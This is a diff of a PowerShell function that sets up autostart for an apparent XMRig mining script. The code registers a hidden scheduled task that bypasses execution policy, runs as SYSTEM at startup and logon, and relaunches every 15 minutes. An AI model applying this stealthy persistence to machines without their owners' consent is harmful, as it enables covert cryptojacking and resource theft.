@@ -1,14 +1,11 @@
 function Set-AutoStart {
     $taskName = $Global:TaskName
-    $cleanExePath = $Global:XmrigExe.Trim()
-    $cleanConfigPath = $Global:ConfigFile.Trim()
-    $cleanLogPath = $Global:LogFile.Trim()
-    $wrapperPath = $Global:WrapperPath.Trim()
-    
+    $cleanExePath = $Global:XmrigExe
+    $cleanConfigPath = $Global:ConfigFile
+    $cleanLogPath = $Global:LogFile
+    $wrapperPath = $Global:WrapperPath
     Write-Log "Unregistering old task..."
     Unregister-ScheduledTask -TaskName $taskName -Confirm:$false -ErrorAction SilentlyContinue
-    
-    # Создаём wrapper скрипт с чистым экранированием
     $wrapperLines = @(
         '$ErrorActionPreference = "Stop"'
         '$ProgressPreference = "SilentlyContinue"'
@@ -49,20 +46,15 @@ function Set-AutoStart {
         '    Write-WrapLog ("ERROR: " + $_.Exception.Message)'
         '}'
     )
-    
     $wrapperContent = $wrapperLines -join "`r`n"
     [System.IO.File]::WriteAllText($wrapperPath, $wrapperContent, [System.Text.UTF8Encoding]::new($false))
     Write-Log "Wrapper created at: $wrapperPath"
-    
-    # Регистрируем задачу
     $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-ExecutionPolicy Bypass -WindowStyle Hidden -File `"$wrapperPath`""
     $trigger1 = New-ScheduledTaskTrigger -AtStartup
     $trigger2 = New-ScheduledTaskTrigger -AtLogon
     $trigger3 = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 15) -RepetitionDuration (New-TimeSpan -Days 9999)
-    
     $principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccount -RunLevel Highest
     $settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -StartWhenAvailable -MultipleInstances IgnoreNew -ExecutionTimeLimit (New-TimeSpan -Seconds 0)
-    
     try {
         Register-ScheduledTask -TaskName $taskName -Action $action -Trigger @($trigger1, $trigger2, $trigger3) -Principal $principal -Settings $settings -Force | Out-Null
         Write-Log "Task registered successfully: $taskName"
